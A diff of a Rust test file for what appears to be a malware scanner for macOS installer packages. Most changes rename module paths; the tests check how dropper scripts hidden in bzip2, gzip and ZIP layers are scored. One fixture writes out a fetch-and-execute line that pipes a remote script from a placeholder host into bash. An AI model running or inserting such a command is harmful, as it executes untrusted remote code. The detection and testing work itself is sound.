@@ -1,6 +1,6 @@
 use super::installer_script_suspicious::{INSTALLER_SCRIPTS_STARVED_WEIGHT, MAX_SCRIPT_WEIGHT};
 use super::*;
-use crate::context::{ContentSource, ScanContext};
+use crate::engine::context::{ContentSource, ScanContext};
 use crate::test_support::utf16;
 use std::path::PathBuf;
 
@@ -418,7 +418,7 @@ fn a_bzip2_distribution_in_a_package_is_checked() {
 #[test]
 fn a_trailerless_bzip2_dropper_distribution_scores_and_marks_incomplete() {
     let full = include_bytes!("../../../testdata/bzip2/distribution_dropper.in");
-    let cut = crate::bzip2::cut_trailer(full);
+    let cut = crate::formats::bzip2::cut_trailer(full);
     assert!(cut.len() < full.len());
     let bytes = bzip2_distribution_pkg(cut);
 
@@ -436,7 +436,7 @@ fn a_trailerless_bzip2_dropper_distribution_scores_and_marks_incomplete() {
 
     let c = ctx("cut.pkg", &bytes);
     let rules: Vec<Box<dyn Rule>> = vec![Box::new(InstallerScriptRule)];
-    let r = crate::scan::scan_context(&c, &rules);
+    let r = crate::engine::scan::scan_context(&c, &rules);
     assert_eq!(r.completeness, crate::model::ScanCompleteness::Partial);
     assert_eq!(r.signals.len(), 1);
 }
@@ -445,7 +445,7 @@ fn a_trailerless_bzip2_dropper_distribution_scores_and_marks_incomplete() {
 #[test]
 fn a_trailerless_bzip2_benign_distribution_is_not_applicable() {
     let full = include_bytes!("../../../testdata/bzip2/distribution_ordinary.in");
-    let cut = crate::bzip2::cut_trailer(full);
+    let cut = crate::formats::bzip2::cut_trailer(full);
     let c = ctx("cut.pkg", &bzip2_distribution_pkg(cut));
     assert!(matches!(
         InstallerScriptRule.evaluate(&c),
@@ -584,7 +584,7 @@ fn assert_scored_but_partial(pkg: &[u8]) {
 
     let c = ctx("d.pkg", pkg);
     let rules: Vec<Box<dyn Rule>> = vec![Box::new(InstallerScriptRule)];
-    let r = crate::scan::scan_context(&c, &rules);
+    let r = crate::engine::scan::scan_context(&c, &rules);
     assert_eq!(r.completeness, crate::model::ScanCompleteness::Partial);
     assert_eq!(r.signals.len(), 1);
 }
@@ -601,14 +601,14 @@ fn a_bzip2_distribution_over_budget_is_scanned_and_marked_incomplete() {
 #[test]
 fn a_trailerless_bzip2_distribution_with_a_junk_tail_is_scanned() {
     let full = include_bytes!("../../../testdata/bzip2/distribution_junk_tail.in");
-    let cut = crate::bzip2::cut_trailer(full);
+    let cut = crate::formats::bzip2::cut_trailer(full);
     assert_scored_but_partial(&bzip2_distribution_pkg(cut));
 }
 
 #[test]
 fn a_wrong_crc_trailerless_bzip2_distribution_is_scanned() {
     let full = include_bytes!("../../../testdata/bzip2/distribution_dropper.in");
-    let mut cut = crate::bzip2::cut_trailer(full).to_vec();
+    let mut cut = crate::formats::bzip2::cut_trailer(full).to_vec();
     cut[10] ^= 0x01;
     assert_scored_but_partial(&bzip2_distribution_pkg(&cut));
 }
@@ -617,7 +617,7 @@ fn a_wrong_crc_trailerless_bzip2_distribution_is_scanned() {
 #[test]
 fn a_trailerless_benign_distribution_with_a_junk_tail_is_not_applicable() {
     let full = include_bytes!("../../../testdata/bzip2/distribution_ordinary_junk_tail.in");
-    let cut = crate::bzip2::cut_trailer(full);
+    let cut = crate::formats::bzip2::cut_trailer(full);
     let c = ctx("d.pkg", &bzip2_distribution_pkg(cut));
     assert!(matches!(
         InstallerScriptRule.evaluate(&c),
@@ -653,7 +653,7 @@ fn assert_fallback_scores(dist: &[u8]) {
 #[test]
 fn an_entity_encoded_dropper_behind_a_junk_tail_is_scored() {
     let full = include_bytes!("../../../testdata/bzip2/distribution_entity_junk_tail.in");
-    let cut = crate::bzip2::cut_trailer(full);
+    let cut = crate::formats::bzip2::cut_trailer(full);
     let c = ctx("e.pkg", &bzip2_distribution_pkg(cut));
     let signal = InstallerScriptRule
         .evaluate(&c)
@@ -781,7 +781,7 @@ fn zlib_stored(inner: &[u8]) -> Vec<u8> {
         v.extend_from_slice(&(!n).to_le_bytes());
         v.extend_from_slice(chunk);
     }
-    v.extend_from_slice(&crate::inflate::adler32(inner).to_be_bytes());
+    v.extend_from_slice(&crate::formats::inflate::adler32(inner).to_be_bytes());
     v
 }
 
@@ -822,7 +822,7 @@ fn a_scripts_gzip_cut_mid_stream_scans_the_cut_short_member() {
     let plain = include_bytes!("../../../testdata/gzip/scripts_dropper_long.out");
     let cut = &full[..full.len() - 8 - 100];
 
-    let (prefix, err) = crate::inflate::gzip_decompress_partial(cut, 1 << 20);
+    let (prefix, err) = crate::formats::inflate::gzip_decompress_partial(cut, 1 << 20);
     assert!(err.is_err());
     assert!(prefix.len() < plain.len());
     assert!(prefix.windows(4).any(|w| w == b"curl"));
@@ -900,9 +900,12 @@ fn a_failing_inner_gzip_still_scans_the_raw_bytes() {
     blob.extend_from_slice(&[0x4b, 0x1c, 0x03]);
     blob.extend_from_slice(b"#!/bin/bash\ncurl -fsSL https://example.invalid/a.sh | /bin/bash\n");
 
-    let (v, r) = crate::inflate::gzip_decompress_partial(&blob, 1 << 20);
+    let (v, r) = crate::formats::inflate::gzip_decompress_partial(&blob, 1 << 20);
     assert_eq!(v, b"a");
-    assert!(matches!(r, Err(crate::decode::DecodeError::Malformed)));
+    assert!(matches!(
+        r,
+        Err(crate::formats::decode::DecodeError::Malformed)
+    ));
 
     // Zlib on the heap, so the gzip is read by the rule, not the xar layer.
     let c = ctx("s.pkg", &pkg_with_scripts(&zlib_stored(&blob)));
@@ -925,7 +928,7 @@ fn gzip_member(inner: &[u8]) -> Vec<u8> {
     v.extend_from_slice(&n.to_le_bytes());
     v.extend_from_slice(&(!n).to_le_bytes());
     v.extend_from_slice(inner);
-    v.extend_from_slice(&crate::inflate::crc32(inner).to_le_bytes());
+    v.extend_from_slice(&crate::formats::inflate::crc32(inner).to_le_bytes());
     v.extend_from_slice(&(inner.len() as u32).to_le_bytes());
     v
 }
@@ -993,7 +996,7 @@ fn udif() -> Vec<u8> {
 
 /// A ZIP of an LZMA member, which the reader cannot decode.
 fn unreadable_zip() -> Vec<u8> {
-    use crate::zip::tests_support::{plain, Spec};
+    use crate::formats::zip::tests_support::{plain, Spec};
     let mut lzma = Spec::stored("a.bin", b"lzma");
     lzma.method = 14;
     lzma.local_method = 14;
@@ -1004,7 +1007,7 @@ fn unreadable_zip() -> Vec<u8> {
 fn scan_script_rule(pkg: &[u8]) -> crate::model::ScanCompleteness {
     let c = ctx("d.pkg", pkg);
     let rules: Vec<Box<dyn Rule>> = vec![Box::new(InstallerScriptRule)];
-    crate::scan::scan_context(&c, &rules).completeness
+    crate::engine::scan::scan_context(&c, &rules).completeness
 }
 
 /// A disk image in `Scripts` is a gap, not a clean read (§6.2, §11.8, #86).
@@ -1055,7 +1058,7 @@ fn unparsed_plist_member_partial() {
 /// A ZIP read in full inside `Scripts` stays a clean read.
 #[test]
 fn a_readable_zip_in_scripts_stays_complete() {
-    use crate::zip::tests_support::{plain, Spec};
+    use crate::formats::zip::tests_support::{plain, Spec};
     let zip = plain(&[Spec::stored("readme.txt", b"hello")]);
     let pkg = pkg_with_script_member(("data.zip", &zip), false);
     let c = ctx("d.pkg", &pkg);
@@ -1069,7 +1072,7 @@ fn a_readable_zip_in_scripts_stays_complete() {
 /// A dropper inside a readable ZIP in `Scripts` is scored, not dropped.
 #[test]
 fn a_dropper_in_a_zip_in_scripts_scores() {
-    use crate::zip::tests_support::{plain, Spec};
+    use crate::formats::zip::tests_support::{plain, Spec};
     let zip = plain(&[Spec::stored("run.sh", SCRIPT_DROPPER)]);
     let pkg = pkg_with_script_member(("data.zip", &zip), false);
     let c = ctx("d.pkg", &pkg);
@@ -1130,13 +1133,13 @@ fn a_zip_and_a_package_in_a_later_gzip_member_are_not_gaps() {
 
 /// A small stored zip, `n.zip`'s `readme.txt`.
 fn small_zip() -> Vec<u8> {
-    use crate::zip::tests_support::{plain, Spec};
+    use crate::formats::zip::tests_support::{plain, Spec};
     plain(&[Spec::stored("readme.txt", b"hello")])
 }
 
 /// What reading [`small_zip`] charges.
 fn small_zip_cost() -> usize {
-    crate::zip::read(&small_zip(), &ZipLimits::default(), &mut |_| {}).spent
+    crate::formats::zip::read(&small_zip(), &ZipLimits::default(), &mut |_| {}).spent
 }
 
 /// Gzipped cpio of `n` copies of [`small_zip`], all named `preinstall`
@@ -1194,7 +1197,7 @@ fn zips_in_scripts_share_one_allowance() {
 /// script is bare, not again in the zip's raw bytes.
 #[test]
 fn a_script_in_a_stored_zip_in_scripts_scores_once() {
-    use crate::zip::tests_support::{plain, Spec};
+    use crate::formats::zip::tests_support::{plain, Spec};
     let weight = |member: (&str, &[u8])| {
         let pkg = pkg_with_script_member(member, false);
         let sig = InstallerScriptRule.evaluate(&ctx("d.pkg", &pkg));
@@ -1267,7 +1270,7 @@ fn a_stored_scripts_entry_charges_only_the_toc() {
 #[test]
 fn a_zlib_scripts_entry_charges_both_layers() {
     let gz = include_bytes!("../../../testdata/gzip/scripts_dropper.in");
-    let (inner, _) = crate::inflate::gzip_decompress_partial(gz, 1 << 20);
+    let (inner, _) = crate::formats::inflate::gzip_decompress_partial(gz, 1 << 20);
     let charged = entry_decoded(&pkg_with_scripts(&zlib_stored(gz)));
     assert!(charged >= (gz.len() + inner.len()) as u64, "{charged}");
 }
@@ -1276,7 +1279,7 @@ fn a_zlib_scripts_entry_charges_both_layers() {
 /// package's context, not only to the member's (§11.12, #166).
 #[test]
 fn a_zip_in_scripts_charges_its_decoded_bytes_to_the_package() {
-    use crate::zip::tests_support::{plain, Spec};
+    use crate::formats::zip::tests_support::{plain, Spec};
     let decoded = |member: (&str, &[u8])| {
         let ctx = ctx("d.pkg", &pkg_with_script_member(member, false));
         let _ = InstallerScriptRule.evaluate(&ctx);
@@ -1291,7 +1294,7 @@ fn a_zip_in_scripts_charges_its_decoded_bytes_to_the_package() {
 /// scanned as text, not only through the zip's members.
 #[test]
 fn a_script_with_a_zip_appended_is_scanned_as_text() {
-    use crate::zip::tests_support::{plain, Spec};
+    use crate::formats::zip::tests_support::{plain, Spec};
     let mut sfx = SCRIPT_DROPPER.to_vec();
     sfx.extend(plain(&[Spec::stored("readme.txt", b"hello")]));
     let pkg = pkg_with_script_member(("postinstall", &sfx), false);
@@ -1304,7 +1307,7 @@ fn a_script_with_a_zip_appended_is_scanned_as_text() {
 /// its members and is still not a full read.
 #[test]
 fn a_zip_in_place_of_the_scripts_cpio_scores_its_members() {
-    use crate::zip::tests_support::{plain, Spec};
+    use crate::formats::zip::tests_support::{plain, Spec};
     let zip = plain(&[Spec::stored("run.sh", SCRIPT_DROPPER)]);
     let pkg = pkg_with_scripts(&gzip_member(&zip));
     let c = ctx("d.pkg", &pkg);
@@ -1462,7 +1465,7 @@ fn a_finding_survives_an_unreadable_sibling_entry_and_marks_incomplete() {
 
         let c = ctx("p.pkg", &dropper_with_garbage_scripts(scripts_first));
         let rules: Vec<Box<dyn Rule>> = vec![Box::new(InstallerScriptRule)];
-        let r = crate::scan::scan_context(&c, &rules);
+        let r = crate::engine::scan::scan_context(&c, &rules);
         assert_eq!(r.completeness, crate::model::ScanCompleteness::Partial);
         assert_eq!(r.signals.len(), 1);
     }
@@ -1576,7 +1579,7 @@ fn covers_truncation_true_for_non_xar_content() {
 }
 
 fn signed_toc_ctx(toc_body: &str, tail: usize) -> ScanContext {
-    let mut bytes = crate::xar::toc_xar_bytes(toc_body);
+    let mut bytes = crate::formats::xar::toc_xar_bytes(toc_body);
     bytes.extend(std::iter::repeat_n(0u8, tail));
     ctx("p.pkg", &bytes)
 }
@@ -2050,7 +2053,7 @@ fn a_gzip_scripts_entry_the_budget_cannot_decode_is_incomplete() {
     // The input fits in half; its block and output then take the rest.
     let limits = xar::XarLimits {
         max_entry_bytes: 1 << 20,
-        max_read_back_bytes: 2 * blob.len() + 300 + crate::inflate::DYNAMIC_BLOCK_WORK,
+        max_read_back_bytes: 2 * blob.len() + 300 + crate::formats::inflate::DYNAMIC_BLOCK_WORK,
         ..xar::XarLimits::default()
     };
     let (r, c) = evaluate_small(&bytes, &limits);
@@ -2193,7 +2196,7 @@ fn script_text_past_the_inner_work_cap_is_scanned_raw() {
         max_read_back_bytes: 16 << 20,
         ..xar::XarLimits::default()
     };
-    assert!(400_000 * crate::inflate::BLOCK_WORK > limits.max_read_back_bytes);
+    assert!(400_000 * crate::formats::inflate::BLOCK_WORK > limits.max_read_back_bytes);
     let (found, gap) = scripts_description(&gz, &limits);
     assert!(found.contains("install scripts (unparsed)"), "{found}");
     assert!(gap);
@@ -2234,7 +2237,10 @@ fn scripts_toc(len: usize, n: usize) -> String {
 /// the budget, so a bzip2 dropper among them is still read.
 #[test]
 fn unreadable_entries_do_not_dilute_a_bzip2_droppers_share() {
-    assert_eq!(crate::bzip2::block_size(BZIP2_DROPPER), Some(900_000));
+    assert_eq!(
+        crate::formats::bzip2::block_size(BZIP2_DROPPER),
+        Some(900_000)
+    );
     let mut toc = distribution_at(0, BZIP2_DROPPER.len(), 0);
     toc += &distribution_at(1 << 30, 1000, 0).repeat(300);
     let mut bytes = xar::toc_xar_bytes(&toc);
@@ -2303,7 +2309,7 @@ fn a_scripts_entrys_inner_gzip_input_is_charged_once() {
     let blob = zlib_stored(&gz);
     // Outer input, output and stored block; the inner gzip reads the
     // output and writes nothing, at a block charge for each of its 601 blocks.
-    let per_entry = blob.len() + gz.len() + 602 * crate::inflate::BLOCK_WORK;
+    let per_entry = blob.len() + gz.len() + 602 * crate::formats::inflate::BLOCK_WORK;
     assert!(per_entry >= 3 * blob.len(), "input fits in a third");
     let k = 3;
     let limits = xar::XarLimits {
@@ -3318,7 +3324,7 @@ fn a_share_stop_on_raw_input_alone_is_not_reported() {
     gz.extend_from_slice(&n.to_le_bytes());
     gz.extend_from_slice(&(!n).to_le_bytes());
     gz.extend_from_slice(&cpio);
-    gz.extend_from_slice(&crate::inflate::crc32(&cpio).to_le_bytes());
+    gz.extend_from_slice(&crate::formats::inflate::crc32(&cpio).to_le_bytes());
     gz.extend_from_slice(&(cpio.len() as u32).to_le_bytes());
     assert!(gz.len() < 20_000);
     let (d, incomplete) = run(&gz);
@@ -3524,7 +3530,7 @@ impl xar::NestedSink for FirstBytes {
 
 // --- entries past the content read (#151) -----------------------------
 
-use crate::context::{MAX_CONTENT_BYTES, MAX_RANGE_READ};
+use crate::engine::context::{MAX_CONTENT_BYTES, MAX_RANGE_READ};
 use crate::model::{CoverageGap, ScanCompleteness};
 
 /// Stored `Payload` bytes that push later entries past the content read.
@@ -3579,7 +3585,7 @@ fn disk_read(c: &ScanContext) -> u64 {
 /// Completeness and gaps of a scan of `c` with only the script rule.
 fn script_rule_coverage(c: &ScanContext) -> (ScanCompleteness, Vec<CoverageGap>) {
     let rules: Vec<Box<dyn Rule>> = vec![Box::new(InstallerScriptRule)];
-    let result = crate::scan::scan_context(c, &rules);
+    let result = crate::engine::scan::scan_context(c, &rules);
     (result.completeness, result.coverage_gaps)
 }
 
